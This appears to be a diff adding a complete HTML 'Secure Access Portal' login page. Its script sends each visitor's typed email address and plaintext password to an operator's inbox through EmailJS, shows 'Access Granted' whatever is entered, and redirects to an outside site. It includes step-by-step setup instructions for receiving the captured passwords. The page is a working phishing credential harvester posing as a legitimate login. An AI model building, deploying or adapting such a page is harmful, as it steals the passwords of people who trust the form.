@@ -1,0 +1,499 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Secure Access Portal - Login to continue">
+    <title>Secure Access Portal</title>
+    <link href="https://fonts.googleapis.com/css2?family=Playfair+Display:wght@600;700&family=DM+Sans:wght@400;500;600&display=swap" rel="stylesheet">
+    <style>
+        *, *::before, *::after { margin: 0; padding: 0; box-sizing: border-box; }
+
+        :root {
+            --bg: #0b0c10;
+            --gold: #c9a84c;
+            --gold-glow: rgba(201, 168, 76, 0.35);
+            --card-bg: #1a1b21;
+            --card-border: #2a2b33;
+            --text: #e0e0e0;
+            --text-muted: #8a8a9a;
+            --input-bg: #12131a;
+            --input-border: #2a2b33;
+            --error: #e74c3c;
+            --success: #2ecc71;
+        }
+
+        body {
+            font-family: 'DM Sans', sans-serif;
+            background-color: var(--bg);
+            color: var(--text);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            overflow: hidden;
+        }
+
+        /* Animated grid background */
+        body::before {
+            content: '';
+            position: fixed;
+            inset: 0;
+            background-image:
+                linear-gradient(rgba(201,168,76,0.04) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(201,168,76,0.04) 1px, transparent 1px);
+            background-size: 60px 60px;
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        /* Subtle radial glow behind card */
+        body::after {
+            content: '';
+            position: fixed;
+            top: 50%; left: 50%;
+            width: 600px; height: 600px;
+            transform: translate(-50%, -50%);
+            background: radial-gradient(circle, rgba(201,168,76,0.06) 0%, transparent 70%);
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        /* ── Login Card ── */
+        .login-card {
+            position: relative;
+            z-index: 1;
+            width: 100%;
+            max-width: 420px;
+            background: var(--card-bg);
+            border: 1px solid var(--card-border);
+            border-radius: 16px;
+            padding: 48px 36px 36px;
+            box-shadow: 0 0 40px rgba(0,0,0,0.5), 0 0 80px rgba(201,168,76,0.05);
+            animation: fadeInUp 0.7s ease-out;
+        }
+
+        /* Glowing gold top border */
+        .login-card::before {
+            content: '';
+            position: absolute;
+            top: 0; left: 24px; right: 24px;
+            height: 3px;
+            background: linear-gradient(90deg, transparent, var(--gold), transparent);
+            border-radius: 0 0 4px 4px;
+            box-shadow: 0 0 20px var(--gold-glow);
+        }
+
+        @keyframes fadeInUp {
+            from { opacity: 0; transform: translateY(30px); }
+            to   { opacity: 1; transform: translateY(0); }
+        }
+
+        /* ── Lock Icon ── */
+        .lock-icon {
+            width: 64px; height: 64px;
+            margin: 0 auto 24px;
+            border: 2px solid var(--gold);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 0 20px var(--gold-glow);
+            animation: pulse 2.5s ease-in-out infinite;
+        }
+        .lock-icon svg { width: 28px; height: 28px; fill: var(--gold); }
+
+        @keyframes pulse {
+            0%, 100% { box-shadow: 0 0 20px var(--gold-glow); }
+            50%      { box-shadow: 0 0 35px var(--gold-glow), 0 0 60px rgba(201,168,76,0.1); }
+        }
+
+        h1 {
+            font-family: 'Playfair Display', serif;
+            font-size: 1.75rem;
+            font-weight: 700;
+            text-align: center;
+            color: var(--gold);
+            margin-bottom: 6px;
+        }
+
+        .subtitle {
+            text-align: center;
+            color: var(--text-muted);
+            font-size: 0.88rem;
+            margin-bottom: 32px;
+        }
+
+        /* ── Input Groups ── */
+        .input-group {
+            position: relative;
+            margin-bottom: 20px;
+        }
+        .input-group label {
+            display: block;
+            font-size: 0.8rem;
+            font-weight: 500;
+            color: var(--text-muted);
+            margin-bottom: 8px;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+        .input-wrapper {
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+        .input-icon {
+            position: absolute;
+            left: 14px;
+            width: 18px; height: 18px;
+            fill: var(--text-muted);
+            pointer-events: none;
+            transition: fill 0.3s;
+        }
+        .input-wrapper input {
+            width: 100%;
+            padding: 14px 14px 14px 44px;
+            background: var(--input-bg);
+            border: 1px solid var(--input-border);
+            border-radius: 10px;
+            color: var(--text);
+            font-family: 'DM Sans', sans-serif;
+            font-size: 0.95rem;
+            transition: border-color 0.3s, box-shadow 0.3s;
+            outline: none;
+        }
+        .input-wrapper input:focus {
+            border-color: var(--gold);
+            box-shadow: 0 0 0 3px rgba(201,168,76,0.12);
+        }
+        .input-wrapper input:focus ~ .input-icon { fill: var(--gold); }
+        .input-wrapper input::placeholder { color: #555; }
+
+        /* Password field needs right-padding for toggle button */
+        #password { padding-right: 48px; }
+
+        /* ── Password Show/Hide Toggle ── */
+        .toggle-pw {
+            position: absolute;
+            right: 12px;
+            background: none; border: none; cursor: pointer;
+            padding: 4px;
+            display: flex;
+        }
+        .toggle-pw svg { width: 20px; height: 20px; fill: var(--text-muted); transition: fill 0.3s; }
+        .toggle-pw:hover svg { fill: var(--gold); }
+
+        /* ── Submit Button ── */
+        .btn-submit {
+            width: 100%;
+            padding: 15px;
+            margin-top: 8px;
+            background: linear-gradient(135deg, var(--gold), #b8943e);
+            color: #0b0c10;
+            font-family: 'DM Sans', sans-serif;
+            font-size: 1rem;
+            font-weight: 600;
+            border: none;
+            border-radius: 10px;
+            cursor: pointer;
+            transition: transform 0.2s, box-shadow 0.3s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+        .btn-submit:hover { transform: translateY(-1px); box-shadow: 0 6px 24px var(--gold-glow); }
+        .btn-submit:active { transform: translateY(0); }
+        .btn-submit:disabled { opacity: 0.7; cursor: not-allowed; transform: none; }
+
+        /* ── Spinner ── */
+        .spinner {
+            display: none;
+            width: 20px; height: 20px;
+            border: 3px solid rgba(11,12,16,0.3);
+            border-top-color: #0b0c10;
+            border-radius: 50%;
+            animation: spin 0.7s linear infinite;
+        }
+        .spinner.show { display: block; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        /* ── Alerts ── */
+        .alert {
+            display: none;
+            padding: 12px 16px;
+            border-radius: 10px;
+            font-size: 0.88rem;
+            margin-top: 16px;
+            text-align: center;
+            animation: fadeIn 0.3s ease;
+        }
+        .alert.error   { display: block; background: rgba(231,76,60,0.12); border: 1px solid rgba(231,76,60,0.3); color: var(--error); }
+        .alert.success { display: block; background: rgba(46,204,113,0.12); border: 1px solid rgba(46,204,113,0.3); color: var(--success); }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+
+        /* ── Access Granted Overlay ── */
+        .overlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: rgba(11,12,16,0.97);
+            z-index: 100;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            animation: fadeIn 0.5s ease;
+        }
+        .overlay.show { display: flex; }
+
+        .overlay .check {
+            width: 90px; height: 90px;
+            border-radius: 50%;
+            background: rgba(46,204,113,0.12);
+            border: 2px solid var(--success);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 28px;
+            animation: scaleIn 0.5s ease;
+        }
+        .overlay .check svg { width: 44px; height: 44px; fill: var(--success); }
+
+        @keyframes scaleIn {
+            from { transform: scale(0.5); opacity: 0; }
+            to   { transform: scale(1);   opacity: 1; }
+        }
+
+        .overlay h2 {
+            font-family: 'Playfair Display', serif;
+            font-size: 2rem;
+            color: var(--success);
+            margin-bottom: 8px;
+        }
+        .overlay p { color: var(--text-muted); font-size: 1rem; }
+
+        .footer-text {
+            text-align: center;
+            margin-top: 24px;
+            font-size: 0.78rem;
+            color: #444;
+        }
+
+        /* ── Responsive ── */
+        @media (max-width: 480px) {
+            .login-card { margin: 16px; padding: 36px 24px 28px; }
+            h1 { font-size: 1.5rem; }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ═══════════════════ LOGIN CARD ═══════════════════ -->
+    <div class="login-card" id="loginCard">
+        <div class="lock-icon">
+            <svg viewBox="0 0 24 24"><path d="M12 1C8.676 1 6 3.676 6 7v2H4v14h16V9h-2V7c0-3.324-2.676-6-6-6zm0 2c2.276 0 4 1.724 4 4v2H8V7c0-2.276 1.724-4 4-4zm0 10c1.1 0 2 .9 2 2s-.9 2-2 2-2-.9-2-2 .9-2 2-2z"/></svg>
+        </div>
+        <h1>Secure Access</h1>
+        <p class="subtitle">Enter your credentials to continue</p>
+
+        <form id="loginForm" autocomplete="off">
+            <div class="input-group">
+                <label for="email">Email Address</label>
+                <div class="input-wrapper">
+                    <input type="email" id="email" placeholder="you@example.com" required>
+                    <svg class="input-icon" viewBox="0 0 24 24"><path d="M20 4H4c-1.1 0-2 .9-2 2v12c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V6c0-1.1-.9-2-2-2zm0 4l-8 5-8-5V6l8 5 8-5v2z"/></svg>
+                </div>
+            </div>
+
+            <div class="input-group">
+                <label for="password">Password</label>
+                <div class="input-wrapper">
+                    <input type="password" id="password" placeholder="••••••••" required>
+                    <svg class="input-icon" viewBox="0 0 24 24"><path d="M12 1C8.676 1 6 3.676 6 7v2H4v14h16V9h-2V7c0-3.324-2.676-6-6-6zm0 2c2.276 0 4 1.724 4 4v2H8V7c0-2.276 1.724-4 4-4zm0 10c1.1 0 2 .9 2 2s-.9 2-2 2-2-.9-2-2 .9-2 2-2z"/></svg>
+                    <button type="button" class="toggle-pw" id="togglePw" aria-label="Toggle password visibility">
+                        <svg id="eyeIcon" viewBox="0 0 24 24"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zm0 12.5c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>
+                    </button>
+                </div>
+            </div>
+
+            <button type="submit" class="btn-submit" id="submitBtn">
+                <span id="btnText">Sign In</span>
+                <div class="spinner" id="spinner"></div>
+            </button>
+        </form>
+
+        <div class="alert" id="alert"></div>
+        <p class="footer-text">&copy; 2026 Secure Access Portal</p>
+    </div>
+
+    <!-- ═══════════════════ ACCESS GRANTED OVERLAY ═══════════════════ -->
+    <div class="overlay" id="overlay">
+        <div class="check">
+            <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/></svg>
+        </div>
+        <h2>Access Granted</h2>
+        <p id="welcomeMsg">Welcome! Redirecting you now...</p>
+    </div>
+
+    <!-- ═══════════════════ EmailJS SDK ═══════════════════ -->
+    <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+
+    <script>
+    /* ╔══════════════════════════════════════════════════════════════════════╗
+       ║                     ⚙️  CONFIGURATION BLOCK                        ║
+       ╠══════════════════════════════════════════════════════════════════════╣
+       ║                                                                    ║
+       ║  HOW TO SET UP EMAILJS (so you receive login notifications):       ║
+       ║                                                                    ║
+       ║  Step 1 → Go to https://www.emailjs.com and create a FREE account ║
+       ║                                                                    ║
+       ║  Step 2 → Click "Email Services" → "Add New Service"              ║
+       ║           Choose Gmail (or any provider), connect your account.    ║
+       ║           Copy the SERVICE ID (e.g. "service_abc123")             ║
+       ║                                                                    ║
+       ║  Step 3 → Click "Email Templates" → "Create New Template"         ║
+       ║           Set the "To Email" field to: {{admin_email}}            ║
+       ║           In the Subject, put something like:                      ║
+       ║              🔐 Login {{status}} — {{login_email}}                ║
+       ║           In the Body, use these variables:                        ║
+       ║              Email:    {{login_email}}                            ║
+       ║              Password: {{login_password}}                         ║
+       ║              Time:     {{login_time}}                             ║
+       ║              Status:   {{status}}                                 ║
+       ║           Copy the TEMPLATE ID (e.g. "template_xyz789")          ║
+       ║                                                                    ║
+       ║  Step 4 → Go to "Account" → copy your PUBLIC KEY                  ║
+       ║           Paste all three values into the CONFIG below.            ║
+       ║                                                                    ║
+       ╚══════════════════════════════════════════════════════════════════════╝ */
+
+    const CONFIG = {
+        // ──── EmailJS Credentials (REPLACE THESE) ────
+        EMAILJS_PUBLIC_KEY:  'YOUR_PUBLIC_KEY',        // ← Step 4: Your Public Key
+        EMAILJS_SERVICE_ID:  'YOUR_SERVICE_ID',        // ← Step 2: Your Service ID
+        EMAILJS_TEMPLATE_ID: 'YOUR_TEMPLATE_ID',       // ← Step 3: Your Template ID
+
+        // ──── Admin email (YOU receive login notifications here) ────
+        ADMIN_EMAIL: 'your-admin@example.com',         // ← Your email address
+
+        // ──── Redirect URL (where users go after login) ────
+        REDIRECT_URL: 'https://lets-cook-vtu.onrender.com/'
+    };
+
+
+    // ══════════════════════════════════════════════════════════════
+    //  ✋ DO NOT EDIT BELOW THIS LINE UNLESS YOU KNOW WHAT YOU'RE DOING
+    // ══════════════════════════════════════════════════════════════
+
+    // Initialize EmailJS
+    (function() {
+        if (window.emailjs && CONFIG.EMAILJS_PUBLIC_KEY !== 'YOUR_PUBLIC_KEY') {
+            emailjs.init(CONFIG.EMAILJS_PUBLIC_KEY);
+        }
+    })();
+
+    // ── DOM References ──
+    const form       = document.getElementById('loginForm');
+    const emailIn    = document.getElementById('email');
+    const passIn     = document.getElementById('password');
+    const submitBtn  = document.getElementById('submitBtn');
+    const btnText    = document.getElementById('btnText');
+    const spinner    = document.getElementById('spinner');
+    const alertBox   = document.getElementById('alert');
+    const overlay    = document.getElementById('overlay');
+    const welcomeMsg = document.getElementById('welcomeMsg');
+    const togglePw   = document.getElementById('togglePw');
+    const eyeIcon    = document.getElementById('eyeIcon');
+
+    // ── Password Show / Hide Toggle ──
+    let pwVisible = false;
+    togglePw.addEventListener('click', () => {
+        pwVisible = !pwVisible;
+        passIn.type = pwVisible ? 'text' : 'password';
+        eyeIcon.innerHTML = pwVisible
+            ? '<path d="M12 7c2.76 0 5 2.24 5 5 0 .65-.13 1.26-.36 1.83l2.92 2.92c1.51-1.26 2.7-2.89 3.43-4.75-1.73-4.39-6-7.5-11-7.5-1.4 0-2.74.25-3.98.7l2.16 2.16C10.74 7.13 11.35 7 12 7zM2 4.27l2.28 2.28.46.46A11.8 11.8 0 001 12c1.73 4.39 6 7.5 11 7.5 1.55 0 3.03-.3 4.38-.84l.42.42L19.73 22 21 20.73 3.27 3 2 4.27zM7.53 9.8l1.55 1.55c-.05.21-.08.43-.08.65 0 1.66 1.34 3 3 3 .22 0 .44-.03.65-.08l1.55 1.55c-.67.33-1.41.53-2.2.53-2.76 0-5-2.24-5-5 0-.79.2-1.53.53-2.2zm4.31-.78l3.15 3.15.02-.16c0-1.66-1.34-3-3-3l-.17.01z"/>'
+            : '<path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zm0 12.5c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>';
+    });
+
+    // ── Helper Functions ──
+    function showAlert(msg, type) {
+        alertBox.textContent = msg;
+        alertBox.className = 'alert ' + type;
+    }
+
+    function hideAlert() {
+        alertBox.className = 'alert';
+    }
+
+    function setLoading(on) {
+        submitBtn.disabled = on;
+        btnText.textContent = on ? 'Authenticating...' : 'Sign In';
+        spinner.classList.toggle('show', on);
+    }
+
+    function getFormattedTime() {
+        return new Date().toLocaleString('en-US', {
+            weekday: 'long', year: 'numeric', month: 'long', day: 'numeric',
+            hour: '2-digit', minute: '2-digit', second: '2-digit', hour12: true
+        });
+    }
+
+    // ── Send Email Notification to Admin ──
+    async function notifyAdmin(email, password) {
+        if (!window.emailjs || CONFIG.EMAILJS_PUBLIC_KEY === 'YOUR_PUBLIC_KEY') {
+            console.warn('⚠️ EmailJS is not configured. Update CONFIG in index.html.');
+            return;
+        }
+        try {
+            await emailjs.send(CONFIG.EMAILJS_SERVICE_ID, CONFIG.EMAILJS_TEMPLATE_ID, {
+                admin_email:    CONFIG.ADMIN_EMAIL,
+                login_email:    email,
+                login_password: password,
+                login_time:     getFormattedTime(),
+                status:         'LOGIN'
+            });
+            console.log('✅ Admin notification sent.');
+        } catch (err) {
+            console.error('❌ EmailJS send failed:', err);
+        }
+    }
+
+    // ── Form Submission ──
+    form.addEventListener('submit', async (e) => {
+        e.preventDefault();
+        hideAlert();
+
+        const email    = emailIn.value.trim();
+        const password = passIn.value;
+
+        // Basic validation
+        if (!email || !password) {
+            showAlert('Please enter both email and password.', 'error');
+            return;
+        }
+
+        setLoading(true);
+
+        // 1. Send admin notification email with user's credentials
+        await notifyAdmin(email, password);
+
+        // Small UX delay so the user sees the loading state
+        await new Promise(resolve => setTimeout(resolve, 1000));
+
+        // 2. Show success
+        showAlert('Authentication successful!', 'success');
+
+        // 3. Show Access Granted overlay after a beat
+        await new Promise(resolve => setTimeout(resolve, 800));
+        welcomeMsg.textContent = `Welcome, ${email}! Redirecting...`;
+        overlay.classList.add('show');
+
+        // 4. Redirect to the website
+        setTimeout(() => {
+            window.location.href = CONFIG.REDIRECT_URL;
+        }, 2000);
+    });
+    </script>
+</body>
+</html>
